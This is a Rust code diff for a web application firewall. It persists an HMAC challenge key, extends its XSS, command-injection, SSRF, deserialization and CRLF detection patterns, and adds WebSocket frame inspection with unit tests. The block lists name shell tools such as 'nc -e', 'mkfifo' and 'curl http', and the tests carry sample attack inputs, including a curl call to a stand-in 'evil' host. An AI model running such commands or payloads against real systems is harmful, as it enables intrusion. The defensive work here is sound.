@@ -21,7 +21,7 @@ const WAF_BAN_IPSET: &str = "waf_ban";
 const CERO_TLS_CERT: &str = "/etc/cero-ve/tls/cert.pem";
 const CERO_TLS_KEY: &str = "/etc/cero-ve/tls/key.pem";
 const MAX_HEAD_BYTES: usize = 32 * 1024;
-const INSPECT_BODY_BYTES: usize = 64 * 1024;
+const INSPECT_BODY_BYTES: usize = 256 * 1024;
 const MAX_ALLOWED_BODY_MB: u32 = 1024;
 
 #[derive(Debug, Clone, Serialize, Deserialize)]
@@ -1638,15 +1638,50 @@ fn effective_tls_paths(cfg: &WafConfig) -> (String, String) {
     }
 }
 
+const WAF_HMAC_KEY_FILE: &str = "/etc/cero-ve/.waf-hmac.key";
+
+fn load_or_create_waf_hmac_raw() -> [u8; 32] {
+    if let Ok(raw) = fs::read_to_string(WAF_HMAC_KEY_FILE) {
+        let h = raw.trim();
+        if h.len() == 64 {
+            let mut out = [0u8; 32];
+            if (0..32).all(|i| {
+                u8::from_str_radix(&h[i * 2..i * 2 + 2], 16)
+                    .map(|b| { out[i] = b; true })
+                    .unwrap_or(false)
+            }) {
+                return out;
+            }
+        }
+    }
+    let hex = crate::auth::random_hex(32);
+    let _ = fs::create_dir_all("/etc/cero-ve");
+    if crate::auth::write_secret_new_file(WAF_HMAC_KEY_FILE, hex.as_bytes()).is_err() {
+        if let Ok(raw) = fs::read_to_string(WAF_HMAC_KEY_FILE) {
+            let h = raw.trim();
+            if h.len() == 64 {
+                let mut out = [0u8; 32];
+                if (0..32).all(|i| {
+                    u8::from_str_radix(&h[i * 2..i * 2 + 2], 16)
+                        .map(|b| { out[i] = b; true })
+                        .unwrap_or(false)
+                }) {
+                    return out;
+                }
+            }
+        }
+        eprintln!("cero-waf: using ephemeral HMAC challenge key (could not persist {WAF_HMAC_KEY_FILE})");
+    }
+    let mut out = [0u8; 32];
+    for i in 0..32 {
+        out[i] = u8::from_str_radix(&hex[i * 2..i * 2 + 2], 16).unwrap_or(0);
+    }
+    out
+}
+
 fn challenge_key() -> &'static ring::hmac::Key {
     static KEY: OnceLock<ring::hmac::Key> = OnceLock::new();
-    KEY.get_or_init(|| {
-        use ring::rand::SecureRandom;
-        let rng = ring::rand::SystemRandom::new();
-        let mut raw = [0u8; 32];
-        let _ = rng.fill(&mut raw);
-        ring::hmac::Key::new(ring::hmac::HMAC_SHA256, &raw)
-    })
+    KEY.get_or_init(|| ring::hmac::Key::new(ring::hmac::HMAC_SHA256, &load_or_create_waf_hmac_raw()))
 }
 
 fn hex_encode(bytes: &[u8]) -> String {
@@ -1950,15 +1985,28 @@ pub fn evaluate_request(
         }
     }
     if cfg.rules.xss && !site_rule_disabled(site, "xss") {
-        const XSS: &[&str] = &["<script", "javascript:", "onerror=", "onload=", "onclick=", "onmouseover=", "document.cookie", "<iframe", "<svg/onload", "<svg onload"];
+        const XSS: &[&str] = &["<script", "javascript:", "vbscript:", "data:text/html", "onerror=", "onload=", "onclick=", "onmouseover=", "onfocus=", "ontoggle=", "onanimationstart=", "srcdoc=", "document.cookie", "<iframe", "<object", "<embed", "<svg/onload", "<svg onload"];
         if let Some(s) = XSS.iter().find(|s| combined.contains(*s)) {
             return WafDecision { action: eff_action, risk_type: "xss".into(), rule_id: "builtin-xss".into(), rule_name: format!("XSS pattern ({s})"), status_code: cfg.block_status };
         }
     }
     if cfg.rules.rce && !site_rule_disabled(site, "rce") {
-        const RCE: &[&str] = &["; cat /etc", ";cat /etc", "| cat /etc", "|cat /etc", "; id", "| id", "&& whoami", "&&whoami", "; whoami", ";whoami", "; uname", ";uname", "| bash", "|bash", "/bin/sh -c", "/bin/bash -c", "nc -e ", "powershell -enc", "shell_exec(", "passthru(", "base64_decode("];
+        const RCE: &[&str] = &["; cat /etc", ";cat /etc", "| cat /etc", "|cat /etc", "; id", "| id", "&& whoami", "&&whoami", "; whoami", ";whoami", "; uname", ";uname", "| bash", "|bash", "/bin/sh -c", "/bin/bash -c", "nc -e ", "mkfifo ", "socat tcp", "curl http", "wget http", "chmod +x", "python -c", "perl -e", "powershell -enc", "shell_exec(", "passthru(", "base64_decode("];
         if let Some(s) = RCE.iter().find(|s| combined.contains(*s)) {
             return WafDecision { action: eff_action, risk_type: "rce".into(), rule_id: "builtin-rce".into(), rule_name: format!("Command injection ({s})"), status_code: cfg.block_status };
+        }
+    }
+    if !site_rule_disabled(site, "deser") {
+        const DESER: &[&str] = &["phar://", "expect://", "gopher://", "dict://", "php://input", "php://filter", "o:8:\"stdclass\"", "aced0005", "ro0abx"];
+        if let Some(s) = DESER.iter().find(|s| combined.contains(*s)) {
+            return WafDecision { action: eff_action, risk_type: "deser".into(), rule_id: "builtin-deser".into(), rule_name: format!("Deserialization or stream wrapper ({s})"), status_code: cfg.block_status };
+        }
+    }
+    if !site_rule_disabled(site, "crlf") {
+        let raw_lc = format!("{}\n{}", uri.to_ascii_lowercase(), body_preview.to_ascii_lowercase());
+        const CRLF: &[&str] = &["\r\nset-cookie:", "\r\nlocation:", "%0d%0aset-cookie:", "%0d%0alocation:", "%0d%0a%0d%0a"];
+        if let Some(s) = CRLF.iter().find(|s| combined.contains(*s) || raw_lc.contains(*s)) {
+            return WafDecision { action: eff_action, risk_type: "crlf".into(), rule_id: "builtin-crlf".into(), rule_name: format!("CRLF header injection ({s})"), status_code: cfg.block_status };
         }
     }
     if !site_rule_disabled(site, "jndi") && combined.contains("${jndi:") {
@@ -1983,7 +2031,7 @@ pub fn evaluate_request(
         }
     }
     if cfg.rules.ssrf && !site_rule_disabled(site, "ssrf") {
-        const SSRF: &[&str] = &["169.254.169.254", "metadata.google.internal", "100.100.100.200"];
+        const SSRF: &[&str] = &["169.254.169.254", "169.254.170.2", "metadata.google.internal", "metadata.azure", "100.100.100.200", "fd00:ec2::254", "0xa9fea9fe", "2852039166"];
         if let Some(s) = SSRF.iter().find(|s| combined.contains(*s)) {
             return WafDecision { action: eff_action, risk_type: "ssrf".into(), rule_id: "builtin-ssrf".into(), rule_name: format!("SSRF metadata target ({s})"), status_code: cfg.block_status };
         }
@@ -3068,7 +3116,230 @@ async fn handle_waf_conn<S: AsyncRead + AsyncWrite + Unpin>(mut client: S, peer:
         }
     }
 
+    if is_ws && site.mode != "off" {
+        let client_cc_owned = client_cc.map(|s| s.to_string());
+        proxy_ws_inspected(
+            client,
+            upstream,
+            cfg,
+            site,
+            client_ip,
+            host,
+            uri.to_string(),
+            headers,
+            geo_hit,
+            client_cc_owned,
+            now,
+        )
+        .await;
+        return;
+    }
+
     let _ = copy_bidirectional(&mut client, &mut upstream).await;
+}
+
+#[derive(Debug, Clone, PartialEq, Eq)]
+struct WsFrameHeader {
+    opcode: u8,
+    masked: bool,
+    mask_key: [u8; 4],
+    header_len: usize,
+    payload_len: usize,
+}
+
+fn parse_ws_frame_header(buf: &[u8]) -> Option<WsFrameHeader> {
+    if buf.len() < 2 {
+        return None;
+    }
+    let opcode = buf[0] & 0x0F;
+    let masked = (buf[1] & 0x80) != 0;
+    let mut len = (buf[1] & 0x7F) as usize;
+    let mut pos = 2usize;
+    if len == 126 {
+        if buf.len() < 4 {
+            return None;
+        }
+        len = u16::from_be_bytes([buf[2], buf[3]]) as usize;
+        pos = 4;
+    } else if len == 127 {
+        if buf.len() < 10 {
+            return None;
+        }
+        let wide = u64::from_be_bytes([buf[2], buf[3], buf[4], buf[5], buf[6], buf[7], buf[8], buf[9]]);
+        len = usize::try_from(wide).unwrap_or(usize::MAX);
+        pos = 10;
+    }
+    let mask_key = if masked {
+        if buf.len() < pos + 4 {
+            return None;
+        }
+        let k = [buf[pos], buf[pos + 1], buf[pos + 2], buf[pos + 3]];
+        pos += 4;
+        k
+    } else {
+        [0u8; 4]
+    };
+    Some(WsFrameHeader { opcode, masked, mask_key, header_len: pos, payload_len: len })
+}
+
+fn unmask_ws_payload(data: &[u8], mask_key: [u8; 4]) -> Vec<u8> {
+    data.iter().enumerate().map(|(i, b)| b ^ mask_key[i % 4]).collect()
+}
+
+#[allow(clippy::too_many_arguments)]
+async fn proxy_ws_inspected<C, U>(
+    client: C,
+    upstream: U,
+    cfg: WafConfig,
+    site: WafSite,
+    client_ip: String,
+    host: String,
+    uri: String,
+    headers: Vec<(String, String)>,
+    geo_hit: Option<WafGeoEntry>,
+    client_cc: Option<String>,
+    now: u64,
+) where
+    C: AsyncRead + AsyncWrite + Unpin,
+    U: AsyncRead + AsyncWrite + Unpin,
+{
+    let (mut cr, mut cw) = tokio::io::split(client);
+    let (mut ur, mut uw) = tokio::io::split(upstream);
+
+    // Wait for upstream handshake response before inspecting RFC 6455 frames.
+    let mut hbuf = Vec::with_capacity(1024);
+    let mut tmp = [0u8; 4096];
+    let head_end = loop {
+        if hbuf.len() >= MAX_HEAD_BYTES {
+            break None;
+        }
+        match tokio::time::timeout(Duration::from_secs(15), ur.read(&mut tmp)).await {
+            Ok(Ok(0)) | Ok(Err(_)) | Err(_) => return,
+            Ok(Ok(n)) => {
+                hbuf.extend_from_slice(&tmp[..n]);
+                if let Some(p) = hbuf.windows(4).position(|w| w == b"\r\n\r\n") {
+                    break Some(p);
+                }
+            }
+        }
+    };
+    if cw.write_all(&hbuf).await.is_err() {
+        return;
+    }
+    let is_101 = head_end
+        .and_then(|p| hbuf[..p].split(|&b| b == b'\n').next())
+        .map(|ln| {
+            let s = String::from_utf8_lossy(ln);
+            s.contains(" 101 ") || s.trim_end().ends_with(" 101")
+        })
+        .unwrap_or(false);
+    if !is_101 {
+        let _ = tokio::select! {
+            _ = tokio::io::copy(&mut cr, &mut uw) => {},
+            _ = tokio::io::copy(&mut ur, &mut cw) => {},
+        };
+        return;
+    }
+
+    let c2u = async {
+        let mut buf = Vec::with_capacity(4096);
+        let mut ctmp = [0u8; 4096];
+        loop {
+            while let Some(hdr) = parse_ws_frame_header(&buf) {
+                if hdr.payload_len > INSPECT_BODY_BYTES {
+                    let hlen = hdr.header_len;
+                    if uw.write_all(&buf[..hlen]).await.is_err() {
+                        return false;
+                    }
+                    buf.drain(..hlen);
+                    let mut left = hdr.payload_len;
+                    while left > 0 {
+                        if !buf.is_empty() {
+                            let take = left.min(buf.len());
+                            if uw.write_all(&buf[..take]).await.is_err() {
+                                return false;
+                            }
+                            buf.drain(..take);
+                            left -= take;
+                        } else {
+                            let want = left.min(ctmp.len());
+                            match cr.read(&mut ctmp[..want]).await {
+                                Ok(0) | Err(_) => return false,
+                                Ok(n) => {
+                                    if uw.write_all(&ctmp[..n]).await.is_err() {
+                                        return false;
+                                    }
+                                    left -= n;
+                                }
+                            }
+                        }
+                    }
+                    continue;
+                }
+                let Some(total) = hdr.header_len.checked_add(hdr.payload_len) else {
+                    return false;
+                };
+                if buf.len() < total {
+                    break;
+                }
+                if hdr.opcode == 0x1 && hdr.masked {
+                    let plain = unmask_ws_payload(&buf[hdr.header_len..total], hdr.mask_key);
+                    let text = String::from_utf8_lossy(&plain);
+                    let dec = evaluate_request(
+                        &cfg,
+                        &site,
+                        &client_ip,
+                        "WS",
+                        &uri,
+                        &headers,
+                        &text,
+                        false,
+                        client_cc.as_deref(),
+                    );
+                    if dec.action == "block" || dec.action == "log" {
+                        let ev = WafEvent {
+                            ts: now_secs().max(now),
+                            client_ip: client_ip.clone(),
+                            country: geo_hit.as_ref().map(|g| g.country_code.clone()).unwrap_or_default(),
+                            country_name: geo_hit.as_ref().map(|g| g.country_name.clone()).unwrap_or_default(),
+                            lat: geo_hit.as_ref().map(|g| g.lat),
+                            lon: geo_hit.as_ref().map(|g| g.lon),
+                            host: host.clone(),
+                            method: "WS".into(),
+                            uri: uri.chars().take(512).collect(),
+                            risk_type: dec.risk_type.clone(),
+                            rule_id: dec.rule_id.clone(),
+                            rule_name: format!("WS frame: {}", dec.rule_name),
+                            action: if dec.action == "block" { "blocked".into() } else { "logged".into() },
+                            site_id: site.id.clone(),
+                            ua: String::new(),
+                        };
+                        record_event(ev, cfg.max_events);
+                        if dec.action == "block" {
+                            return true;
+                        }
+                    }
+                }
+                if uw.write_all(&buf[..total]).await.is_err() {
+                    return false;
+                }
+                buf.drain(..total);
+            }
+            match cr.read(&mut ctmp).await {
+                Ok(0) | Err(_) => return false,
+                Ok(n) => buf.extend_from_slice(&ctmp[..n]),
+            }
+        }
+    };
+
+    let blocked = tokio::select! {
+        b = c2u => b,
+        _ = tokio::io::copy(&mut ur, &mut cw) => false,
+    };
+    if blocked {
+        // RFC 6455 Close frame with status 1008 (Policy Violation).
+        let _ = cw.write_all(&[0x88, 0x02, 0x03, 0xF0]).await;
+    }
 }
 
 #[cfg(test)]
@@ -3290,6 +3561,19 @@ mod tests {
     }
 
     #[test]
+    fn crs_extended_deser_crlf_ssrf_and_benign() {
+        let cfg = WafConfig::default();
+        let site = test_site("block");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/?f=phar:///tmp/x.phar", &[], "", false, None).risk_type, "deser");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "POST", "/api", &[], "rO0ABXNyABFqYXZh", false, None).risk_type, "deser");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/redir?u=x%0d%0aSet-Cookie:a=1", &[], "", false, None).risk_type, "crlf");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/fetch?u=http://2852039166/latest", &[], "", false, None).risk_type, "ssrf");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/?q=<svg+onfocus=alert(1)>", &[], "", false, None).risk_type, "xss");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/?cmd=curl+http://evil/x", &[], "", false, None).risk_type, "rce");
+        assert_eq!(evaluate_request(&cfg, &site, "203.0.113.1", "GET", "/products?page=2&sort=name", &[], "", false, None).action, "allow");
+    }
+
+    #[test]
     fn js_challenge_cookie_sign_and_verify() {
         let c = make_challenge_cookie("203.0.113.9", 5000);
         let hdrs = vec![("Cookie".into(), format!("foo=bar; _cero_waf_ok={c}"))];
@@ -3390,5 +3674,33 @@ mod tests {
         let (over7, cnt7) = check_rate_limit_count(&mut rates, "s1", "1.2.3.4", 2, 107);
         assert!(over7 && cnt7 == 7);
         assert!(!post_challenge_cc_allowed(cnt7, 2));
+    }
+
+    #[test]
+    fn parses_and_unmasks_ws_client_frames() {
+        let mask = [0x37, 0xFA, 0x21, 0x3D];
+        let payload = b"1 UNION SELECT 1";
+        let mut frame = vec![0x81, 0x80 | payload.len() as u8];
+        frame.extend_from_slice(&mask);
+        for (i, b) in payload.iter().enumerate() {
+            frame.push(b ^ mask[i % 4]);
+        }
+        let hdr = parse_ws_frame_header(&frame).expect("7-bit masked frame");
+        assert_eq!(hdr.opcode, 0x1);
+        assert!(hdr.masked);
+        assert_eq!(hdr.payload_len, payload.len());
+        let plain = unmask_ws_payload(&frame[hdr.header_len..hdr.header_len + hdr.payload_len], hdr.mask_key);
+        assert_eq!(&plain, payload);
+        let d = evaluate_request(&WafConfig::default(), &test_site("block"), "203.0.113.1", "WS", "/ws", &[], &String::from_utf8_lossy(&plain), false, None);
+        assert_eq!(d.action, "block");
+        assert_eq!(d.risk_type, "sqli");
+
+        let big_payload_len = 300u16;
+        let mut f16 = vec![0x81, 0x80 | 126];
+        f16.extend_from_slice(&big_payload_len.to_be_bytes());
+        f16.extend_from_slice(&mask);
+        let h16 = parse_ws_frame_header(&f16).expect("16-bit masked frame");
+        assert_eq!(h16.payload_len, 300);
+        assert_eq!(h16.header_len, 8);
     }
 }
